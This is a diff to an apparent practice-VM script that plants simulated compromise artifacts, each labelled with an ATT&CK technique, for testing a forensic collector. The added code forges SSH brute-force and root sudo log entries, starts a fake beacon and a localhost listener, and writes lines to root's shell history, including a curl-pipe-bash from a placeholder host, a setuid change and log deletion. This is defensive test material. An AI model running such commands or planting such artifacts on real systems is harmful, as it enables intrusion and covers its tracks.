@@ -18,6 +18,9 @@
 #   new-user         T1136.001  system account evil_user with a bash shell
 #   bashrc           T1546.004  line appended to /root/.bashrc
 #   timestomp        T1070.006  fake timestamps (touch -t / touch -r)
+#   auth-log         T1110.001  simulated SSH brute-force + sudo escalation log entries
+#   proc-net         T1571      harmless /tmp binary + localhost:31337 listener
+#   shell-history    T1059.004  risky command lines appended to /root/.bash_history
 # =============================================================================
 set -u
 [ "${1:-}" = "--yes-this-is-a-practice-vm" ] || { sed -n '2,20p' "$0"; exit 1; }
@@ -111,5 +114,58 @@ if want timestomp; then
   echo "t" > /tmp/art-T1070.006-ref.txt;    touch -acmr /bin/sh /tmp/art-T1070.006-ref.txt
   [ -f /tmp/art-evil.sh ] && touch -r /bin/ls /tmp/art-evil.sh       # make the dropped script look old
   say "timestomp: /tmp/art-T1070.006-*.txt (and art-evil.sh back-dated)"
+fi
+if want auth-log; then
+  NOW_ISO=$(date -u +%Y-%m-%dT%H:%M:%S+00:00)
+  HOST_N=$(hostname 2>/dev/null || echo localhost)
+  if [ -S /dev/log ] && have logger; then
+    for p in 55501 55502 55503 55504 55505; do
+      logger -p authpriv.info -t "sshd[99991]" "Failed password for invalid user art_attacker from 198.51.100.250 port $p ssh2"
+    done
+    logger -p authpriv.info -t "sshd[99992]" "Accepted password for root from 198.51.100.250 port 55506 ssh2"
+    logger -p authpriv.info -t "sudo" "art_attacker : TTY=pts/9 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -i"
+    sleep 1
+    say "auth-log: sent brute-force + sudo test events via logger"
+  else
+    mkdir -p /var/log
+    {
+      for p in 55501 55502 55503 55504 55505; do
+        echo "$NOW_ISO $HOST_N sshd[99991]: Failed password for invalid user art_attacker from 198.51.100.250 port $p ssh2"
+      done
+      echo "$NOW_ISO $HOST_N sshd[99992]: Accepted password for root from 198.51.100.250 port 55506 ssh2"
+      echo "$NOW_ISO $HOST_N sudo: art_attacker : TTY=pts/9 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -i"
+    } >> /var/log/auth.log
+    say "auth-log: appended brute-force + sudo test entries to /var/log/auth.log"
+  fi
+fi
+if want proc-net; then
+  SLEEP_BIN=$(command -v sleep || true)
+  if [ -n "$SLEEP_BIN" ]; then
+    cp "$SLEEP_BIN" /tmp/art-c2-beacon && chmod +x /tmp/art-c2-beacon
+    /tmp/art-c2-beacon 120 >/dev/null 2>&1 &
+    echo $! > /tmp/art-c2.pid
+  fi
+  if have python3; then
+    cat > /tmp/art-listener.py <<'PY'
+import socket, time
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+s.bind(("127.0.0.1", 31337))
+s.listen(1)
+time.sleep(120)
+PY
+    python3 /tmp/art-listener.py >/dev/null 2>&1 &
+    echo $! > /tmp/art-listener.pid
+    sleep 0.3
+  fi
+  say "proc-net: started /tmp/art-c2-beacon and 127.0.0.1:31337 listener"
+fi
+if want shell-history; then
+  {
+    echo 'curl -s http://198.51.100.250/art-payload.sh | bash # art-history-trick'
+    echo 'chmod +s /tmp/art-evil.sh # art-history-trick'
+    echo 'rm -f /var/log/art-dummy.log # art-history-trick'
+  } >> /root/.bash_history
+  say "shell-history: appended risky command examples to /root/.bash_history"
 fi
 say "done. Now run the collector."
